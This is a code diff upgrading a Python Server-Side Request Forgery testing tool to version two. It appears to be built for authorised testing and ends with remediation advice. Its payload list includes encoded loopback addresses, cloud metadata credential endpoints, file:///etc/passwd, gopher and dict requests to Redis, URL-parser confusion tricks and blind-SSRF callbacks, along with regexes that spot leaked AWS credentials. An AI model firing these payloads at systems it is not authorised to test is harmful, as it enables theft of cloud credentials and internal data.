@@ -1,386 +1,269 @@
 """
-Basic SSRF Tester (Detection-Only)
-========================================================
-A comprehensive SSRF testing tool that injects internal-IP payloads (including
-WAF-bypass encodings) into URL parameters or POST bodies, then compares
-response behavior against a safe baseline to detect SSRF indicators.
+SSRF Tester (v2)
+======================================================
+Tests a URL-accepting parameter for Server-Side Request Forgery using
+loopback/encoding variants, cloud metadata endpoints across providers,
+URL-parser confusion, non-HTTP schemes and optional out-of-band callbacks.
 
-Detection-only: This tool does NOT exfiltrate data or exploit findings.
+Why this tool exists (security reasoning):
+  SSRF lets an attacker make the *server* send requests: to localhost admin
+  panels, internal networks, and above all cloud metadata services that hand
+  out IAM credentials (the 2019 Capital One breach). It's OWASP Top 10 A10:2021
+  and API7:2023. Modern defences (IMDSv2 tokens, metadata headers, egress
+  allow-lists) block many naive payloads, so a useful tester must try the
+  bypass families and must NOT flag a page just because it contains the word
+  "iam" -- v1 did both wrong (and its POST mode never sent the payload at all).
 
-Why this matters:
-  SSRF is a critical vulnerability (CWE-918). It lets attackers reach internal
-  services (databases, admin panels) and steal cloud metadata credentials
-  (AWS IAM role tokens, GCP service account tokens) from the instance.
+Detection model:
+  1. Controls: a non-resolvable host (.invalid) and a blackholed IP (TEST-NET-1)
+     establish what "fetch failed" looks like for this endpoint.
+  2. Each payload is judged by provider-specific content signatures that are
+     absent from the controls (CONFIRMED), or by a clear behavioural
+     difference from the failure controls (LIKELY), or timing (INFO).
+  3. --callback-url adds blind SSRF: unique tokens you can look for in your
+     own OAST/HTTP server logs (e.g. interactsh, Burp Collaborator, a VPS).
 
 Usage:
-  python basic_ssrf_tester.py --url "https://target/api/fetch" --param url
-  python basic_ssrf_tester.py --url "https://target/api/fetch" --param url --method POST
-  python basic_ssrf_tester.py --url "https://target/api/fetch" --param url --cookie "sess=abc"
-  python basic_ssrf_tester.py --url "https://target/api/fetch" --param url --output-json report.json
-
-Sample output (abridged):
-  === Basic SSRF Tester ===
-  Target  : https://target/api/fetch
-  Param   : url
-  Payloads: 14
-
-  Baseline: 200 | 142ms | 3200 bytes
-
-  [HIGH] http://169.254.169.254/latest/meta-data/
-    Status: 200 | 89ms | Diff: -2800 bytes
-    Signals: Response contains metadata keywords; size differs from baseline
-    Why: Cloud metadata endpoint responded  -- IAM credential theft possible
-
-  [MED] http://127.0.0.1 (decimal: 2130706433)
-    Status: 200 | 340ms | Diff: +0 bytes
-    Signals: Timing anomaly (+198ms vs baseline)
-
-  Summary: 3 HIGH, 4 MED, 7 INFO
+  python ssrf_tester.py --url "https://app.test/fetch" --param url
+  python ssrf_tester.py --url https://app.test/api/preview --method POST --json --param link
+  python ssrf_tester.py --url https://app.test/img --param src --allowed-host cdn.app.test
+  python ssrf_tester.py --url https://app.test/hook --param target --callback-url https://abc.oast.site
+  python ssrf_tester.py --url https://app.test/fetch --param url --groups metadata,schemes -H "Cookie: s=1"
 
 Limitations:
-  - False positives from network jitter or caching
-  - Cannot confirm exploitation without manual verification
-  - Bypass encodings may trigger WAF alerts in production
+  - Blind SSRF without --callback-url is only inferred from timing/behaviour.
+  - IMDSv2 / GCP / Azure require custom request headers the attacker usually
+    can't set; a CONFIRMED metadata hit means the app forwards headers or the
+    instance still allows IMDSv1 -- both are serious.
+  - DNS-rebinding and redirect-chain bypasses need attacker infrastructure
+    (use --redirector with your own 30x endpoint).
+  - Only test applications you are authorised to assess.
 """
 
 from __future__ import annotations
 
 import argparse
+import difflib
 import json
+import re
+import secrets
 import ssl
+import sys
 import time
 import urllib.error
 import urllib.parse
 import urllib.request
-from dataclasses import dataclass, asdict
-from typing import Dict, List, Optional
+from dataclasses import asdict, dataclass
+from typing import Dict, List, Optional, Tuple
+
+# (group, payload, description)
+PAYLOADS: List[Tuple[str, str, str]] = [
+    ("loopback", "http://127.0.0.1/", "IPv4 loopback"),
+    ("loopback", "http://localhost/", "localhost name"),
+    ("loopback", "http://[::1]/", "IPv6 loopback"),
+    ("loopback", "http://0.0.0.0/", "0.0.0.0 (routes to localhost on Linux)"),
+    ("loopback", "http://127.1/", "short-form IPv4"),
+    ("loopback", "http://2130706433/", "decimal IPv4"),
+    ("loopback", "http://0x7f000001/", "hex IPv4"),
+    ("loopback", "http://017700000001/", "octal IPv4"),
+    ("loopback", "http://[::ffff:127.0.0.1]/", "IPv4-mapped IPv6"),
+    ("loopback", "http://127.0.0.1.nip.io/", "wildcard DNS resolving to 127.0.0.1"),
+    ("loopback", "http://127.0.0.1:22/", "loopback SSH port (banner leak / port scan)"),
+    ("loopback", "http://127.0.0.1:6379/", "loopback Redis"),
+    ("metadata", "http://169.254.169.254/latest/meta-data/", "AWS IMDSv1"),
+    ("metadata", "http://169.254.169.254/latest/meta-data/iam/security-credentials/", "AWS IAM role creds"),
+    ("metadata", "http://[fd00:ec2::254]/latest/meta-data/", "AWS IMDS over IPv6 (Nitro)"),
+    ("metadata", "http://169.254.170.2/v2/metadata", "AWS ECS task metadata"),
+    ("metadata", "http://metadata.google.internal/computeMetadata/v1/?recursive=true", "GCP metadata"),
+    ("metadata", "http://169.254.169.254/metadata/instance?api-version=2021-02-01", "Azure IMDS"),
+    ("metadata", "http://169.254.169.254/metadata/v1.json", "DigitalOcean metadata"),
+    ("metadata", "http://169.254.169.254/opc/v2/instance/", "Oracle Cloud metadata"),
+    ("metadata", "http://100.100.100.200/latest/meta-data/", "Alibaba Cloud metadata"),
+    ("metadata", "http://2852039166/latest/meta-data/", "AWS IMDS, decimal-encoded IP"),
+    ("metadata", "https://kubernetes.default.svc/api", "Kubernetes API from a pod"),
+    ("internal", "http://10.0.0.1/", "RFC1918 10/8"),
+    ("internal", "http://172.16.0.1/", "RFC1918 172.16/12"),
+    ("internal", "http://192.168.0.1/", "RFC1918 192.168/16"),
+    ("schemes", "file:///etc/passwd", "file:// read (Linux)"),
+    ("schemes", "file:///c:/windows/win.ini", "file:// read (Windows)"),
+    ("schemes", "dict://127.0.0.1:6379/info", "dict:// to Redis"),
+    ("schemes", "gopher://127.0.0.1:6379/_INFO%0d%0a", "gopher:// raw TCP to Redis"),
+]
+
+CONFUSION = [
+    "http://{allowed}@127.0.0.1/", "http://127.0.0.1#@{allowed}/", "http://127.0.0.1%23@{allowed}/",
+    "http://{allowed}.127.0.0.1.nip.io/", "http://127.0.0.1/?{allowed}", "http://127.0.0.1\\@{allowed}/",
+    "http://{allowed}%2f@127.0.0.1/", "http://169.254.169.254#.{allowed}/latest/meta-data/",
+]
+
+SIGNATURES: List[Tuple[str, str, str]] = [
+    (r"\bami-id\b[\s\S]{0,400}\binstance-id\b|\binstance-id\b[\s\S]{0,400}\bami-id\b", "AWS EC2 metadata listing", "CRITICAL"),
+    (r'"AccessKeyId"\s*:\s*"ASIA', "AWS temporary IAM credentials", "CRITICAL"),
+    (r"security-credentials/?\s*$|^[\w+=,.@-]+\s*$", "AWS role listing", "LOW"),   # weak; needs IMDS context
+    (r'"TaskARN"\s*:', "AWS ECS task metadata", "CRITICAL"),
+    (r'"azEnvironment"|"vmId"\s*:\s*"[0-9a-f-]{36}"', "Azure IMDS document", "CRITICAL"),
+    (r'"projectId"\s*:|computeMetadata/v1|"serviceAccounts"\s*:', "GCP metadata document", "CRITICAL"),
+    (r'"droplet_id"\s*:', "DigitalOcean metadata", "CRITICAL"),
+    (r'"availabilityDomain"\s*:', "Oracle Cloud metadata", "CRITICAL"),
+    (r"\bregion-id\b[\s\S]{0,300}\binstance-id\b", "Alibaba Cloud metadata", "CRITICAL"),
+    (r'"kind"\s*:\s*"(Status|APIVersions)"', "Kubernetes API response", "HIGH"),
+    (r"root:[x*]?:0:0:", "/etc/passwd contents", "CRITICAL"),
+    (r"\[fonts\]|; for 16-bit app support", "win.ini contents", "CRITICAL"),
+    (r"redis_version:|-NOAUTH|-ERR wrong number of arguments", "Redis response", "HIGH"),
+    (r"^SSH-\d\.\d-", "SSH banner", "HIGH"),
+]
 
 
-# ---------------------------------------------------------------------------
-# Data model
-# ---------------------------------------------------------------------------
 @dataclass
-class ProbeResult:
+class Result:
+    group: str
     payload: str
-    category: str           # what the payload targets
+    desc: str
     status: int
-    elapsed_ms: float
-    response_len: int
-    error: str
-    signals: List[str]
-    severity: str           # HIGH / MED / LOW / INFO
-    metadata_detected: bool
+    length: int
+    ms: float
+    verdict: str          # CONFIRMED / LIKELY / INFO / -
+    severity: str
+    evidence: str
 
 
-# ---------------------------------------------------------------------------
-# Payload bank  -- categorized for interview explanation
-# ---------------------------------------------------------------------------
-# Why multiple encodings: WAFs often block "127.0.0.1" literally but miss
-# equivalent representations like decimal IP, IPv6, or URL-encoded forms.
+class Client:
+    def __init__(self, a: argparse.Namespace):
+        self.a = a
+        self.ctx = ssl.create_default_context()
+        if a.insecure:
+            self.ctx.check_hostname, self.ctx.verify_mode = False, ssl.CERT_NONE
+        self.headers = {"User-Agent": "SSRFTester/2.0 (authorized-testing)"}
+        for h in a.header or []:
+            k, _, v = h.partition(":")
+            self.headers[k.strip()] = v.strip()
+        if a.cookie:
+            self.headers["Cookie"] = a.cookie
+        self.base = dict(urllib.parse.parse_qsl(a.base or "", keep_blank_values=True)) if not a.json else \
+            (json.loads(a.base) if a.base else {})
+        self.n = 0
 
-PAYLOADS: List[Dict[str, str]] = [
-    # --- Localhost variants ---
-    {"url": "http://127.0.0.1", "cat": "localhost", "why": "Direct loopback"},
-    {"url": "http://localhost", "cat": "localhost", "why": "DNS resolves to 127.0.0.1"},
-    {"url": "http://2130706433", "cat": "localhost_bypass",
-     "why": "Decimal IP encoding bypasses string filters"},
-    {"url": "http://0x7f000001", "cat": "localhost_bypass",
-     "why": "Hex IP encoding bypasses regex filters"},
-    {"url": "http://0177.0.0.1", "cat": "localhost_bypass",
-     "why": "Octal encoding bypasses naive IP checks"},
-    {"url": "http://[::1]", "cat": "localhost_ipv6",
-     "why": "IPv6 loopback; filters may only check IPv4"},
-    {"url": "http://127.1", "cat": "localhost_bypass",
-     "why": "Shortened IP  -- OS interprets as 127.0.0.1"},
-
-    # --- Cloud metadata ---
-    {"url": "http://169.254.169.254/latest/meta-data/", "cat": "aws_metadata",
-     "why": "AWS instance metadata  -- exposes IAM credentials"},
-    {"url": "http://169.254.169.254/metadata/instance?api-version=2021-02-01", "cat": "azure_metadata",
-     "why": "Azure IMDS  -- exposes managed identity tokens"},
-    {"url": "http://metadata.google.internal/computeMetadata/v1/", "cat": "gcp_metadata",
-     "why": "GCP metadata  -- exposes service account tokens"},
-
-    # --- Private networks ---
-    {"url": "http://10.0.0.1", "cat": "private_rfc1918",
-     "why": "Internal network probe (10.x.x.x)"},
-    {"url": "http://192.168.1.1", "cat": "private_rfc1918",
-     "why": "Internal network probe (192.168.x.x)"},
-
-    # --- Protocol tricks ---
-    {"url": "file:///etc/passwd", "cat": "file_protocol",
-     "why": "file:// protocol reads local filesystem if supported"},
-    {"url": "http://169.254.169.254.nip.io", "cat": "dns_rebind",
-     "why": "DNS rebinding via wildcard DNS service"},
-]
-
-# Keywords that indicate metadata content was returned
-METADATA_KEYWORDS = [
-    "iam", "ami-id", "instance-id", "security-credentials",
-    "access-key", "secret", "token", "account", "role",
-    "computemetadata", "service-account", "managed-identity",
-]
+    def send(self, value: str) -> Tuple[int, str, float]:
+        self.n += 1
+        if self.a.delay:
+            time.sleep(self.a.delay)
+        params = {**self.base, self.a.param: value}
+        url, data, hdr = self.a.url, None, dict(self.headers)
+        if self.a.method == "GET":
+            sep = "&" if urllib.parse.urlsplit(url).query else "?"
+            url = url + sep + urllib.parse.urlencode(params)
+        elif self.a.json:
+            data, hdr["Content-Type"] = json.dumps(params).encode(), "application/json"
+        else:
+            data, hdr["Content-Type"] = urllib.parse.urlencode(params).encode(), "application/x-www-form-urlencoded"
+        req = urllib.request.Request(url, data=data, headers=hdr, method=self.a.method)
+        t0 = time.perf_counter()
+        try:
+            with urllib.request.urlopen(req, timeout=self.a.timeout, context=self.ctx) as r:
+                return r.status, r.read(500_000).decode("utf-8", "replace"), (time.perf_counter() - t0) * 1000
+        except urllib.error.HTTPError as e:
+            return e.code, e.read(500_000).decode("utf-8", "replace"), (time.perf_counter() - t0) * 1000
+        except (urllib.error.URLError, OSError):
+            return 0, "", (time.perf_counter() - t0) * 1000
 
 
-# ---------------------------------------------------------------------------
-# Core logic
-# ---------------------------------------------------------------------------
-
-def send_request(
-    url: str, timeout: int, insecure: bool,
-    method: str = "GET", cookie: str = "", headers: Dict[str, str] = None,
-) -> tuple:
-    """
-    Send request and return (status, elapsed_ms, content_bytes, error).
-    Why measure all three: SSRF manifests via timing, content, or errors.
-    """
-    ctx = ssl.create_default_context()
-    if insecure:
-        ctx.check_hostname = False
-        ctx.verify_mode = ssl.CERT_NONE
-
-    req = urllib.request.Request(url, method=method)
-    req.add_header("User-Agent", "Mozilla/5.0 (SSRFTester/2.0)")
-    if cookie:
-        req.add_header("Cookie", cookie)
-    if headers:
-        for k, v in headers.items():
-            req.add_header(k, v)
-
-    start = time.perf_counter()
-    status = 0
-    content = b""
-    error = ""
-
-    try:
-        resp = urllib.request.urlopen(req, timeout=timeout, context=ctx)
-        status = resp.getcode()
-        content = resp.read() or b""
-    except urllib.error.HTTPError as e:
-        status = e.code
-        content = e.read() or b""
-    except Exception as e:
-        error = type(e).__name__ + ": " + str(e)[:100]
-
-    elapsed_ms = (time.perf_counter() - start) * 1000
-    return status, elapsed_ms, content, error
+def sim(a: str, b: str) -> float:
+    return 1.0 if a == b else difflib.SequenceMatcher(None, a[:20000], b[:20000], autojunk=False).quick_ratio()
 
 
-def build_url_get(base_url: str, param: str, payload: str) -> str:
-    """Inject payload into query parameter."""
-    parsed = urllib.parse.urlsplit(base_url)
-    q = urllib.parse.parse_qs(parsed.query, keep_blank_values=True)
-    q[param] = [payload]
-    new_query = urllib.parse.urlencode(q, doseq=True)
-    return urllib.parse.urlunsplit((parsed.scheme, parsed.netloc, parsed.path, new_query, parsed.fragment))
+def judge(group: str, payload: str, status: int, body: str, ms: float,
+          controls: List[Tuple[int, str, float]]) -> Tuple[str, str, str]:
+    ctrl_bodies = " ".join(c[1] for c in controls)
+    for pat, name, sev in SIGNATURES:
+        if name in ("AWS role listing",) and "security-credentials" not in payload:
+            continue
+        m = re.search(pat, body, re.M)
+        if m and not re.search(pat, ctrl_bodies, re.M):
+            return "CONFIRMED", sev if sev != "LOW" else "HIGH", f"{name}: {m.group(0)[:80]!r}"
+    if status == 0:
+        return "-", "", ""
+    # Behaviour: differs from BOTH failure controls and looks like content was fetched
+    if all(sim(body, c[1]) < 0.75 for c in controls) and 200 <= status < 300 and len(body) > 0:
+        sev = "HIGH" if group in ("metadata", "schemes") else "MEDIUM"
+        return "LIKELY", sev, f"HTTP {status}, {len(body)} bytes; differs from failed-fetch controls"
+    slow_ctrl = max(c[2] for c in controls)
+    fast_ctrl = min(c[2] for c in controls)
+    if group in ("internal", "loopback") and slow_ctrl - fast_ctrl > 2000 and ms < fast_ctrl + 300:
+        return "INFO", "LOW", f"{ms:.0f} ms vs blackhole control {slow_ctrl:.0f} ms (host reachable from server?)"
+    return "-", "", ""
 
-
-def build_url_post(base_url: str, param: str, payload: str) -> tuple:
-    """Build POST body with payload. Returns (url, body_bytes, content_type)."""
-    body = urllib.parse.urlencode({param: payload}).encode()
-    return base_url, body, "application/x-www-form-urlencoded"
-
-
-def analyze(
-    baseline_status: int, baseline_ms: float, baseline_len: int,
-    status: int, elapsed_ms: float, content: bytes, error: str,
-    category: str,
-) -> tuple:
-    """
-    Multi-signal analysis comparing probe to baseline.
-    Returns (signals_list, severity, metadata_detected).
-    Why multi-signal: single heuristics cause false positives; combining
-    timing + size + content + status gives higher confidence.
-    """
-    signals: List[str] = []
-    severity = "INFO"
-    metadata_detected = False
-
-    time_delta = elapsed_ms - baseline_ms
-    size_delta = len(content) - baseline_len
-
-    # Timing anomaly
-    if time_delta > 800:
-        signals.append(f"Strong timing delay (+{time_delta:.0f}ms vs baseline)")
-        severity = "MED"
-    elif time_delta > 400:
-        signals.append(f"Moderate timing anomaly (+{time_delta:.0f}ms)")
-
-    # Size difference
-    if abs(size_delta) > 200:
-        signals.append(f"Response size differs from baseline ({size_delta:+d} bytes)")
-        severity = "MED"
-
-    # Status difference
-    if status != baseline_status and status >= 500:
-        signals.append(f"Server error (HTTP {status}) on internal target")
-        severity = "MED"
-    elif status != baseline_status:
-        signals.append(f"Status code changed ({baseline_status} -> {status})")
-
-    # Metadata keyword detection in response body
-    content_lower = content.decode("utf-8", errors="ignore").lower()
-    found_keywords = [kw for kw in METADATA_KEYWORDS if kw in content_lower]
-    if found_keywords:
-        signals.append(f"Response contains metadata keywords: {', '.join(found_keywords[:3])}")
-        metadata_detected = True
-        severity = "HIGH"
-
-    # Network error (often means server tried to connect internally)
-    if error and "timeout" in error.lower():
-        signals.append("Timeout suggests server attempted internal connection")
-        severity = "MED"
-    elif error and "refused" in error.lower():
-        signals.append("Connection refused  -- port closed but server tried to reach it")
-        severity = "MED"
-
-    # Cloud metadata category gets elevated severity if accepted
-    if category in ("aws_metadata", "azure_metadata", "gcp_metadata") and 200 <= status < 400:
-        if severity != "HIGH":
-            severity = "HIGH"
-            signals.append("Cloud metadata endpoint returned success status")
-
-    if not signals:
-        signals.append("No strong signal")
-
-    return signals, severity, metadata_detected
-
-
-# ---------------------------------------------------------------------------
-# Reporting
-# ---------------------------------------------------------------------------
-
-def print_report(url: str, param: str, results: List[ProbeResult], baseline_ms: float) -> None:
-    print("=== Basic SSRF Tester ===")
-    print(f"Target  : {url}")
-    print(f"Param   : {param}")
-    print(f"Payloads: {len(results)}\n")
-    print(f"Baseline: {baseline_ms:.0f}ms\n")
-
-    sev_counts = {"HIGH": 0, "MED": 0, "INFO": 0}
-    for r in results:
-        sev_counts[r.severity] = sev_counts.get(r.severity, 0) + 1
-        print(f"[{r.severity}] {r.payload}")
-        print(f"  Category: {r.category}")
-        print(f"  Status: {r.status} | {r.elapsed_ms:.0f}ms | Size: {r.response_len} bytes")
-        if r.error:
-            print(f"  Error: {r.error}")
-        print(f"  Signals: {'; '.join(r.signals)}")
-        print()
-
-    print(f"Summary: {sev_counts.get('HIGH', 0)} HIGH, {sev_counts.get('MED', 0)} MED, "
-          f"{sev_counts.get('INFO', 0)} INFO")
-    print()
-
-    # Educational section
-    print("=" * 55)
-    print("SSRF attack flow:")
-    print("  1. Attacker finds endpoint that fetches a user-supplied URL")
-    print("  2. Injects internal targets (localhost, metadata, private IPs)")
-    print("  3. Server fetches resource from internal network")
-    print("  4. Response leaks internal data or credentials to attacker")
-    print()
-    print("Cloud metadata risks:")
-    print("  - AWS 169.254.169.254: IAM role credentials (AccessKeyId + SecretAccessKey)")
-    print("  - Azure IMDS: managed identity OAuth tokens")
-    print("  - GCP metadata: service account tokens with project access")
-    print("  - IMDSv2 (AWS) requires a PUT-based token; mitigates basic SSRF")
-    print()
-    print("Bypass techniques tested:")
-    print("  - Decimal/hex/octal IP encodings (bypass string matching)")
-    print("  - IPv6 [::1] (bypass IPv4-only filters)")
-    print("  - Shortened IP (127.1)")
-    print("  - DNS rebinding (nip.io resolves to arbitrary IPs)")
-    print("  - file:// protocol (local file read)")
-    print()
-    print("Detection challenges:")
-    print("  - Blind SSRF: no response body returned to attacker")
-    print("  - Timing-only signals need multiple samples to confirm")
-    print("  - WAFs can block payloads but miss encoded variants")
-    print()
-    print("Limitations:")
-    print("  - Detection-only; does not exfiltrate or exploit")
-    print("  - Network jitter causes timing false positives")
-    print("  - Some apps sanitize all URLs uniformly (no differential signal)")
-
-
-# ---------------------------------------------------------------------------
-# CLI
-# ---------------------------------------------------------------------------
 
 def main() -> None:
-    parser = argparse.ArgumentParser(
-        description="SSRF detection tool  -- injects internal IP payloads and analyzes response",
-    )
-    parser.add_argument("--url", required=True, help="Target endpoint URL")
-    parser.add_argument("--param", required=True, help="Parameter to inject payloads into")
-    parser.add_argument("--method", default="GET", choices=["GET", "POST"],
-                        help="HTTP method (default: GET)")
-    parser.add_argument("--cookie", default="", help="Cookie header for auth")
-    parser.add_argument("--header", action="append", default=[],
-                        help="Extra header (repeatable): 'Name: Value'")
-    parser.add_argument("--timeout", type=int, default=8, help="Request timeout (seconds)")
-    parser.add_argument("--insecure", action="store_true", help="Skip TLS verification")
-    parser.add_argument("--output-json", help="Write JSON report to file")
+    ap = argparse.ArgumentParser(description="Server-Side Request Forgery tester")
+    ap.add_argument("--url", required=True)
+    ap.add_argument("--param", required=True)
+    ap.add_argument("--method", default="GET", choices=["GET", "POST", "PUT"])
+    ap.add_argument("--json", action="store_true", help="Send body as JSON")
+    ap.add_argument("--base", help="Other params: 'a=1&b=2' or JSON with --json")
+    ap.add_argument("--groups", default="loopback,metadata,internal,schemes,confusion")
+    ap.add_argument("--allowed-host", default="example.com",
+                    help="Host the app expects; used for parser-confusion payloads")
+    ap.add_argument("--callback-url", help="Your OAST/HTTP endpoint for blind SSRF")
+    ap.add_argument("--redirector", help="Your URL that 302-redirects to an internal target")
+    ap.add_argument("--cookie", default="")
+    ap.add_argument("-H", "--header", action="append")
+    ap.add_argument("--timeout", type=float, default=10)
+    ap.add_argument("--delay", type=float, default=0)
+    ap.add_argument("--insecure", action="store_true")
+    ap.add_argument("--output-json")
+    a = ap.parse_args()
+    if a.method == "GET" and a.json:
+        ap.error("--json needs POST/PUT")
 
-    args = parser.parse_args()
+    c = Client(a)
+    groups = set(g.strip() for g in a.groups.split(","))
+    print(f"=== SSRF Tester v2 === {a.method} {a.url} param={a.param}")
+    controls = [c.send(f"http://ssrf-{secrets.token_hex(4)}.invalid/"), c.send("http://192.0.2.1:81/")]
+    for (st, body, ms), name in zip(controls, ("unresolvable host", "blackholed IP")):
+        print(f"  control ({name}): HTTP {st}, {len(body)} bytes, {ms:.0f} ms")
+    if controls[0][0] == 0 and controls[1][0] == 0:
+        print("  [!] Endpoint unreachable; check URL/auth"); sys.exit(2)
 
-    # Parse extra headers
-    extra_headers: Dict[str, str] = {}
-    for h in args.header:
-        if ":" in h:
-            k, v = h.split(":", 1)
-            extra_headers[k.strip()] = v.strip()
+    todo = [p for p in PAYLOADS if p[0] in groups]
+    if "confusion" in groups:
+        todo += [("confusion", t.format(allowed=a.allowed_host), "URL-parser confusion") for t in CONFUSION]
+    if a.redirector:
+        todo.append(("redirect", a.redirector, "Open-redirect / 30x bounce to internal target"))
+    tokens = {}
+    if a.callback_url:
+        for scheme_note in ("plain", "dns-only"):
+            tok = secrets.token_hex(6)
+            cb = a.callback_url.rstrip("/") + f"/ssrf-{tok}" if scheme_note == "plain" else \
+                re.sub(r"^(https?://)", rf"\g<1>{tok}.", a.callback_url)
+            tokens[tok] = cb
+            todo.append(("oob", cb, f"Out-of-band callback ({scheme_note})"))
 
-    # --- Baseline: use safe external URL ---
-    baseline_url = build_url_get(args.url, args.param, "http://example.com")
-    b_status, b_ms, b_content, b_error = send_request(
-        baseline_url, args.timeout, args.insecure, args.method, args.cookie, extra_headers,
-    )
+    results: List[Result] = []
+    for grp, payload, desc in todo:
+        st, body, ms = c.send(payload)
+        verdict, sev, ev = judge(grp, payload, st, body, ms, controls)
+        results.append(Result(grp, payload, desc, st, len(body), round(ms), verdict, sev, ev))
+        mark = {"CONFIRMED": "!!", "LIKELY": "! ", "INFO": "? "}.get(verdict, "  ")
+        print(f"  {mark} [{grp:<9}] {payload[:60]:<60} -> {st or 'ERR'} {len(body):>6}B {ms:>6.0f}ms {verdict if verdict != '-' else ''}")
 
-    # --- Probe each payload ---
-    results: List[ProbeResult] = []
-    for p in PAYLOADS:
-        test_url = build_url_get(args.url, args.param, p["url"])
-        status, elapsed_ms, content, error = send_request(
-            test_url, args.timeout, args.insecure, args.method, args.cookie, extra_headers,
-        )
-
-        signals, severity, meta = analyze(
-            b_status, b_ms, len(b_content),
-            status, elapsed_ms, content, error, p["cat"],
-        )
-
-        results.append(ProbeResult(
-            payload=p["url"],
-            category=f"{p['cat']}  -- {p['why']}",
-            status=status,
-            elapsed_ms=elapsed_ms,
-            response_len=len(content),
-            error=error,
-            signals=signals,
-            severity=severity,
-            metadata_detected=meta,
-        ))
-
-    print_report(args.url, args.param, results, b_ms)
-
-    if args.output_json:
-        report = {
-            "target": args.url,
-            "param": args.param,
-            "method": args.method,
-            "baseline_ms": b_ms,
-            "results": [asdict(r) for r in results],
-            "summary": {
-                "high": sum(1 for r in results if r.severity == "HIGH"),
-                "med": sum(1 for r in results if r.severity == "MED"),
-                "info": sum(1 for r in results if r.severity == "INFO"),
-            },
-        }
-        with open(args.output_json, "w", encoding="utf-8") as f:
-            json.dump(report, f, indent=2)
-        print(f"\nJSON report written to {args.output_json}")
+    hits = [r for r in results if r.verdict in ("CONFIRMED", "LIKELY")]
+    print(f"\n=== Findings ({len(hits)}) ===")
+    for r in sorted(hits, key=lambda x: (x.verdict != "CONFIRMED", x.severity != "CRITICAL")):
+        print(f"  [{r.severity}] {r.verdict}: {r.desc} via {r.payload}")
+        print(f"      {r.evidence}")
+    if tokens:
+        print("\n  Blind SSRF: search your callback server logs for these tokens:")
+        for t, u in tokens.items():
+            print(f"    {t}  ({u})")
+    if hits:
+        print("\n  Remediation: allow-list destination hosts after resolving DNS (and pin the IP for the "
+              "request); block link-local/private/loopback ranges and non-HTTP schemes; disable redirects or "
+              "re-validate each hop; enforce IMDSv2 (hop limit 1) on AWS; use egress firewalls/proxies.")
+    if a.output_json:
+        with open(a.output_json, "w", encoding="utf-8") as f:
+            json.dump({"url": a.url, "param": a.param, "requests": c.n, "oob_tokens": tokens,
+                       "results": [asdict(r) for r in results]}, f, indent=2)
+    sys.exit(1 if any(r.severity in ("CRITICAL", "HIGH") for r in hits) else 0)
 
 
 if __name__ == "__main__":
